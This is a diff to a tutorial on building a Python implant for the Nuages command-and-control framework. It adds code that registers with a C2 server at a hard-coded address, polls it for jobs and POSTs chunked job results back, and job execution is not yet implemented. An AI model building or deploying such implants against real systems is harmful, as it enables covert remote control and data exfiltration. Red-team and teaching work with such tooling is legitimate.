@@ -66,7 +66,7 @@ Now that we can talk to Nuages, we can get started by implementing the different
 We can find a brief description of the implant logic [here](https://github.com/p3nt4/Nuages/wiki/Creating-an-Implant), and the API documentation can be found [here](https://github.com/p3nt4/Nuages/wiki/Implant-API).
 
 ### Registering the Implant
-The first thing the implant must do is registering. Using the /register API calls, the Implant provides some information about itself to the server and receives an ID in exchange. We can create a NuagesImplant class and a register method to obtain the id:
+The first thing the implant must do is registering. Using the **register** API call, the Implant provides some information about itself to the server and receives an ID in exchange. We can create a NuagesImplant class and a register method to obtain the id:
 
 ```python
 def __init__(self, nuages, config):
@@ -121,7 +121,7 @@ When we run the code, we can see in the client that the implant is successfully 
 ![REGISTERED](https://user-images.githubusercontent.com/19682240/80867944-2d6e2480-8c65-11ea-89fb-60ef1e17c91d.png)
 
 ### Heartbeats
-Now that our implant is registered, we can implement the main method of our implant. The start method will get it started and the heartbeat method will be called periodically. The heartbeat API call is used to send jobs to the Implant: the Implant sends its ID and received a list of jobs from the server.
+Now that our implant is registered, we can implement the main method of our implant. The start method will get it started and the heartbeat method will be called periodically. The **heartbeat **API call is used to send jobs to the Implant: the Implant sends its ID and received a list of jobs from the server.
 
 ```python
 def heartbeat(self):
@@ -136,6 +136,8 @@ def start(self):
         jobs = self.heartbeat()
         time.sleep(int(config["sleep"]))
 
+```
+
 ```python
 nuages = NuagesConnector("http://192.168.49.133:8080","password")
 config = {}
@@ -143,4 +145,44 @@ config["sleep"] = "1"
 implant = NuagesImplant(nuages, config)
 implant.start()
 ```
+
+### Job result
+The last API call we need to implement before being able to execute jobs is **jobresult**. This API call is used by the Implant to return the result of a job to the Server. If the result is too long, it can be chunked into pieces.
+
+```python
+def jobResult(self, job_id, result, error):
+    # The implant wont send more than this amount of data per request
+    buffersize = int(self.config["buffersize"])
+    i = 0
+    l = len(result)
+
+    # If the result is empty a single request is needed
+    if(l == 0):
+        data = json.dumps({'moreData': False,\
+            'jobId': job_id,\
+            'result': "",\
+            'error': error})
+        self.nuages.POST("jobResult", data)
+        return
+
+    # Let's chunk the result into pieces and submit them to the server
+    while(i < l):
+        if(i + buffersize >= l):
+            data = json.dumps({
+            'moreData': False,\
+            'jobId': job_id,\
+            'result': result[i:],\
+            'error': error})
+        else:
+            data = json.dumps({
+            'moreData': True,\
+            'jobId': job_id,\
+            'result': result[i:i+buffersize],\
+            'error': error})
+        i += buffersize
+        self.nuages.POST("jobResult", data)
+    
+```
+Now that we have our basic API calls implemented we can start implementing our first jobs!
+
 
